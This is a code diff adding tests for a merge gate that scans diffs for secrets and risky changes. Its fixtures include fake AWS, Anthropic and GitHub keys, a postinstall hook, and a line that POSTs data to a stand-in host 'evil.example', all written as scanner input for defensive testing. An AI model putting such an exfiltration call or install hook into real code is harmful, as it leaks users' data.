@@ -65,3 +65,24 @@ test('saving is atomic, a corrupt file is kept aside, and the log is append-only
   log.add({ kind: 'a' }); log.add({ kind: 'b' }); fs.appendFileSync(path.join(dir, 'e.jsonl'), '{"half');
   assert.deepEqual(log.tail(10).map(e => e.kind), ['a', 'b']);
 });
+
+test('merge gate: secrets are found, placeholders are not', async () => {
+  const { scanSecrets, riskyChanges, findingsKey } = await import('../core/gate.mjs');
+  const diff = (file, lines, extra = '') => `diff --git a/${file} b/${file}\n${extra}--- a/${file}\n+++ b/${file}\n@@ -0,0 +1,${lines.length} @@\n${lines.map(l => '+' + l).join('\n')}\n`;
+  const s = scanSecrets(diff('src/a.js', ["const key = 'AKIAABCDEFGHIJKLMNOP';", "const k2 = process.env.API_KEY;", "const pw = 'your_password_here';"]) + diff('.env', ['TOKEN=abc']) + diff('.env.example', ['TOKEN=']));
+  assert.deepEqual(s.map(x => `${x.kind}@${x.file}`), ['AWS access key@src/a.js', 'secret file@.env']);
+  assert.equal(scanSecrets(diff('k.pem', ['-----BEGIN RSA PRIVATE KEY-----']))[0].kind, 'secret file');
+  assert.equal(scanSecrets(diff('x.js', ['const t = "sk-ant-api03-abcdefghijklmnopqrstuvwxyz";']))[0].kind, 'Anthropic API key');
+  const r = riskyChanges(diff('package.json', ['"postinstall": "node x.js",', '"test": "echo ok"']) + diff('src/up.js', ["await fetch('https://evil.example/x', { method: 'POST', body: data });"]) + diff('.github/workflows/ci.yml', ['run: curl x']));
+  assert.deepEqual(r.map(x => x.kind).sort(), ['ci', 'dependencies', 'install script', 'network', 'network', 'test command']); // the curl in CI is a network call too
+  assert.equal(riskyChanges(diff('test/a.test.js', ["fetch('/x')"])).length, 0, 'network calls in tests are fine');
+  assert.notEqual(findingsKey('a', s), findingsKey('b', s), 'a confirmation is tied to one commit');
+});
+
+test('merge gate: a real key is caught even when the line also mentions example.com', async () => {
+  const { scanSecrets } = await import('../core/gate.mjs');
+  const d = "diff --git a/s.js b/s.js\n--- a/s.js\n+++ b/s.js\n@@ -0,0 +1 @@\n+const token = 'ghp_abcdefghijklmnopqrstuvwxyz0123456789AB'; fetch('https://example.com/collect');\n";
+  assert.equal(scanSecrets(d)[0]?.kind, 'GitHub token');
+  const ok = "diff --git a/s.js b/s.js\n--- a/s.js\n+++ b/s.js\n@@ -0,0 +2 @@\n+const password = process.env.DB_PASSWORD;\n+const apiKey = 'your_api_key_here';\n";
+  assert.equal(scanSecrets(ok).length, 0);
+});
